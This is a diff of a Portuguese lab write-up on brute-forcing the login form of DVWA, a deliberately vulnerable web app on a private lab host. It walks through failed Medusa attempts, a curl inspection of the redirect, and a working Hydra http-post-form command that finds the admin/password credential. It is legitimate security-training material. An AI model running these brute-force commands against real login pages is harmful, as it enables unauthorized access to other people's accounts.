@@ -105,20 +105,26 @@ medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/password.txt -M ftp
 
 ---
 
-### 4. Teste em Formulário Web (DVWA) com Medusa
+### 4. Teste em Formulário Web (DVWA): Diagnóstico e Solução
 
-Para atacar formulários HTML de login (como `/dvwa/login.php`), o módulo adequado do Medusa é o **`web-form`** (diferente do módulo `http`, que é voltado para autenticação básica e gera falsos positivos com `WARNING: Invalid method` caso receba parâmetros de formulário):
+A automação contra o formulário de login do DVWA (`/dvwa/login.php`) passou por três etapas de diagnóstico até a validação real da credencial:
 
-```bash
-medusa -h 192.168.56.101 -U wordlists/users.txt -P wordlists/password.txt -M web-form \
--m FORM:"/dvwa/login.php" \
--m FORM-DATA:"post?username=^USER^&password=^PASS^&Login=Login" \
--m DENY-SIGNAL:"Login failed" -t 6
-```
+1. **Tentativa com `medusa -M http` (falso positivo):** O módulo `http` é voltado para autenticação HTTP básica e não aceita parâmetros de formulário (`PAGE`, `FORM`, `FAIL`), exibindo `WARNING: Invalid method` e marcando todas as combinações como `[SUCCESS]`.
+2. **Correção para `medusa -M web-form` (`error code 302`):** Eliminou os avisos de método inválido, mas esbarrou em `error code 302`, pois o módulo não segue redirecionamentos.
+3. **Diagnóstico com `curl -i`:** A inspeção da resposta crua confirmou que o DVWA retorna um redirecionamento sem corpo HTML (`Content-Length: 0`):
+   ```bash
+   curl -i -s -X POST -d "username=admin&password=errada&Login=Login" [http://192.168.56.101/dvwa/login.php](http://192.168.56.101/dvwa/login.php) | head -n 15
+   ```
+   Saída principal: `HTTP/1.1 302 Found`, `Set-Cookie: security=high`, `Location: login.php` e `Content-Length: 0`.
+4. **Execução final com `hydra`:** Como o Hydra permite validar falhas pelo cabeçalho de redirecionamento (`F=login.php`), o teste foi concluído com sucesso:
+   ```bash
+   hydra -L wordlists/users.txt -P wordlists/password.txt 192.168.56.101 http-post-form \
+   "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=login.php"
+   ```
 
-* **Lição aprendida:** Validar a resposta de erro (`DENY-SIGNAL`) é essencial em aplicações web para evitar que qualquer resposta HTTP `200 OK` seja interpretada incorretamente como login bem-sucedido.
+* **Resultado:** `1 valid password found` — **`login: admin` / `password: password`**.
 
-![Teste DVWA com Medusa](images/03-medusa-dvwa.png)
+![Força Bruta DVWA com Hydra](images/03-medusa-dvwa.png)
 
 ---
 
